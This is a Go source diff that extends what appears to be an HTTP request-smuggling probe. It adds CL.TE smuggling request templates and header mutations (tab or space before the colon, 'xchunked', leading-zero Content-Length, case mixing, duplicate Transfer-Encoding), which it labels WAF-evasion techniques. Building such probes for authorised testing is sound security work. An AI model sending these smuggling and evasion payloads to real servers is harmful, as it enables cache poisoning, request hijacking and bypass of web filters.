@@ -163,6 +163,46 @@ func (m Mutator) Apply(name string, target Target) ([]byte, Mutation, error) {
 		body := "\r\n0\r\n\r\n"
 		raw := fmt.Sprintf("GET %s HTTP/1.1\r\nHost: %s\r\n%sUser-Agent: omnislash-probe/1\r\nTransfer-Encoding: chunked\r\nConnection: keep-alive\r\n\r\n%s", spec.Path, target.HostHeader(), injected, body)
 		return []byte(raw), mut, nil
+	case "te_tab":
+		mut = Mutation{Name: name, Category: "framing", Description: "TE header with tab before colon for CL.TE obfuscation"}
+		body := "0\r\n\r\nG"
+		raw := fmt.Sprintf("GET %s HTTP/1.1\r\nHost: %s\r\n%sUser-Agent: omnislash-probe/1\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 6\r\nTransfer-Encoding\t: chunked\r\nConnection: keep-alive\r\n\r\n%s", spec.Path, target.HostHeader(), injected, body)
+		return []byte(raw), mut, nil
+	case "te_xchunked":
+		mut = Mutation{Name: name, Category: "framing", Description: "TE xchunked obfuscation for CL.TE"}
+		body := "0\r\n\r\nG"
+		raw := fmt.Sprintf("GET %s HTTP/1.1\r\nHost: %s\r\n%sUser-Agent: omnislash-probe/1\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 6\r\nTransfer-Encoding: xchunked\r\nConnection: keep-alive\r\n\r\n%s", spec.Path, target.HostHeader(), injected, body)
+		return []byte(raw), mut, nil
+	case "cl_leading_zero":
+		mut = Mutation{Name: name, Category: "framing", Description: "CL leading zero obfuscation for CL.TE"}
+		body := "0\r\n\r\nG"
+		raw := fmt.Sprintf("GET %s HTTP/1.1\r\nHost: %s\r\n%sUser-Agent: omnislash-probe/1\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 06\r\nTransfer-Encoding: chunked\r\nConnection: keep-alive\r\n\r\n%s", spec.Path, target.HostHeader(), injected, body)
+		return []byte(raw), mut, nil
+	case "case_mixing":
+		mut = Mutation{Name: name, Category: "framing", Description: "TE case mixing for CL.TE"}
+		body := "0\r\n\r\nG"
+		raw := fmt.Sprintf("GET %s HTTP/1.1\r\nHost: %s\r\n%sUser-Agent: omnislash-probe/1\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 6\r\nTrAnSfEr-EnCoDiNg: chunked\r\nConnection: keep-alive\r\n\r\n%s", spec.Path, target.HostHeader(), injected, body)
+		return []byte(raw), mut, nil
+	case "te_space_before_colon":
+		mut = Mutation{Name: name, Category: "framing", Description: "TE space before colon for CL.TE"}
+		body := "0\r\n\r\nG"
+		raw := fmt.Sprintf("GET %s HTTP/1.1\r\nHost: %s\r\n%sUser-Agent: omnislash-probe/1\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 6\r\nTransfer-Encoding : chunked\r\nConnection: keep-alive\r\n\r\n%s", spec.Path, target.HostHeader(), injected, body)
+		return []byte(raw), mut, nil
+	case "te_value_tab":
+		mut = Mutation{Name: name, Category: "framing", Description: "TE tab in value for CL.TE"}
+		body := "0\r\n\r\nG"
+		raw := fmt.Sprintf("GET %s HTTP/1.1\r\nHost: %s\r\n%sUser-Agent: omnislash-probe/1\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 6\r\nTransfer-Encoding:\tchunked\r\nConnection: keep-alive\r\n\r\n%s", spec.Path, target.HostHeader(), injected, body)
+		return []byte(raw), mut, nil
+	case "te_double":
+		mut = Mutation{Name: name, Category: "framing", Description: "duplicate TE with identity+chunked for CL.TE"}
+		body := "0\r\n\r\nG"
+		raw := fmt.Sprintf("GET %s HTTP/1.1\r\nHost: %s\r\n%sUser-Agent: omnislash-probe/1\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 6\r\nTransfer-Encoding: identity\r\nTransfer-Encoding: chunked\r\nConnection: keep-alive\r\n\r\n%s", spec.Path, target.HostHeader(), injected, body)
+		return []byte(raw), mut, nil
+	case "cl_te_smuggle":
+		mut = Mutation{Name: name, Category: "framing", Description: "baseline CL.TE smuggle carrier"}
+		body := "0\r\n\r\nG"
+		raw := fmt.Sprintf("GET %s HTTP/1.1\r\nHost: %s\r\n%sUser-Agent: omnislash-probe/1\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 6\r\nTransfer-Encoding: chunked\r\nConnection: keep-alive\r\n\r\n%s", spec.Path, target.HostHeader(), injected, body)
+		return []byte(raw), mut, nil
 	default:
 		return nil, mut, fmt.Errorf("unknown mutation %q", name)
 	}
@@ -238,6 +278,11 @@ const (
 	MutationOWSInValue         = MutationMode(obfuscation.FramingOWSInValue)
 	MutationConflictingFraming = MutationMode(obfuscation.FramingConflictingHeaders)
 	MutationChunkBoundaryExt   = MutationMode(obfuscation.FramingChunkBoundary)
+
+	// WAF-evasion framing mutations used by mutation fallback. Opt-in only.
+	MutationTETab          MutationMode = "te_tab"
+	MutationTEXChunked     MutationMode = "te_xchunked"
+	MutationCLLeadingZero  MutationMode = "cl_leading_zero"
 )
 
 var mutationModeOrder = []MutationMode{
@@ -374,6 +419,18 @@ func (m *PayloadMutator) Mutate(basePayload []byte, seed int64) ([]byte, error) 
 			return nil, err
 		}
 		buf = append(buf[:0], transformed...)
+	case MutationTETab:
+		buf = mutateTETab(buf)
+	case MutationTEXChunked:
+		buf = mutateTEXChunked(buf)
+	case MutationCLLeadingZero:
+		buf = mutateCLLeadingZero(buf)
+	case "te_space_before_colon":
+		buf = mutateTESpaceBeforeColon(buf)
+	case "te_value_tab":
+		buf = mutateTEValueTab(buf)
+	case "te_double":
+		buf = mutateTEDouble(buf)
 	default:
 		return nil, fmt.Errorf("probe: unknown mutation mode %q", mode)
 	}
@@ -520,6 +577,112 @@ func caseRewrite(rng *rand.Rand) func([]byte, []byte) ([]byte, []byte) {
 		}
 		return out, value
 	}
+}
+
+// mutateTETab injects a tab before the colon in Transfer-Encoding header:
+// "Transfer-Encoding: chunked" -> "Transfer-Encoding\t: chunked".
+func mutateTETab(raw []byte) []byte {
+	at := bytes.Index(raw, requestSeparator)
+	if at < 0 {
+		return raw
+	}
+	head, body := raw[:at], raw[at+len(requestSeparator):]
+	lines := bytes.Split(head, []byte("\r\n"))
+	out := make([]byte, 0, len(raw)+1)
+	for i, line := range lines {
+		if i > 0 {
+			out = append(out, '\r', '\n')
+		}
+		colon := bytes.IndexByte(line, ':')
+		if colon > 0 && asciiEqualFold(line[:colon], []byte("Transfer-Encoding")) {
+			out = append(out, line[:colon]...)
+			out = append(out, '\t', ':')
+			out = append(out, line[colon+1:]...)
+			continue
+		}
+		out = append(out, line...)
+	}
+	out = append(out, requestSeparator...)
+	return append(out, body...)
+}
+
+// mutateTEXChunked obfuscates TE value: "chunked" -> "xchunked".
+func mutateTEXChunked(raw []byte) []byte {
+	return rewriteRequestHeaders(raw, func(key, value []byte) ([]byte, []byte) {
+		if !asciiEqualFold(key, []byte("Transfer-Encoding")) {
+			return key, value
+		}
+		v := bytes.Replace(value, []byte("chunked"), []byte("xchunked"), 1)
+		return key, v
+	})
+}
+
+// mutateCLLeadingZero adds a leading zero to Content-Length value.
+func mutateCLLeadingZero(raw []byte) []byte {
+	return rewriteRequestHeaders(raw, func(key, value []byte) ([]byte, []byte) {
+		if !asciiEqualFold(key, []byte("Content-Length")) {
+			return key, value
+		}
+		trimmed := bytes.TrimSpace(value)
+		if len(trimmed) == 0 {
+			return key, value
+		}
+		out := append(leadingOWS(value), '0')
+		out = append(out, trimmed...)
+		return key, out
+	})
+}
+
+func mutateTESpaceBeforeColon(raw []byte) []byte {
+	at := bytes.Index(raw, requestSeparator)
+	if at < 0 { return raw }
+	head, body := raw[:at], raw[at+len(requestSeparator):]
+	lines := bytes.Split(head, []byte("\r\n"))
+	out := make([]byte, 0, len(raw)+1)
+	for i, line := range lines {
+		if i > 0 { out = append(out, '\r', '\n') }
+		colon := bytes.IndexByte(line, ':')
+		if colon > 0 && asciiEqualFold(line[:colon], []byte("Transfer-Encoding")) {
+			out = append(out, line[:colon]...)
+			out = append(out, ' ', ':')
+			out = append(out, line[colon+1:]...)
+			continue
+		}
+		out = append(out, line...)
+	}
+	out = append(out, requestSeparator...)
+	return append(out, body...)
+}
+
+func mutateTEValueTab(raw []byte) []byte {
+	return rewriteRequestHeaders(raw, func(key, value []byte) ([]byte, []byte) {
+		if !asciiEqualFold(key, []byte("Transfer-Encoding")) { return key, value }
+		if bytes.HasPrefix(value, []byte(" ")) {
+			return key, append([]byte("\t"), bytes.TrimLeft(value, " ")...)
+		}
+		return key, append([]byte("\t"), value...)
+	})
+}
+
+func mutateTEDouble(raw []byte) []byte {
+	at := bytes.Index(raw, requestSeparator)
+	if at < 0 { return raw }
+	head, body := raw[:at], raw[at+len(requestSeparator):]
+	lines := bytes.Split(head, []byte("\r\n"))
+	out := make([]byte, 0, len(raw)+64)
+	inserted := false
+	for i, line := range lines {
+		if i > 0 { out = append(out, '\r', '\n') }
+		out = append(out, line...)
+		colon := bytes.IndexByte(line, ':')
+		if !inserted && colon > 0 && asciiEqualFold(line[:colon], []byte("Transfer-Encoding")) {
+			out = append(out, '\r', '\n')
+			out = append(out, []byte("Transfer-Encoding: identity")...)
+			inserted = true
+		}
+	}
+	out = append(out, requestSeparator...)
+	return append(out, body...)
 }
 
 // shiftRequestBoundary performs one fitness-directed edit of a framing
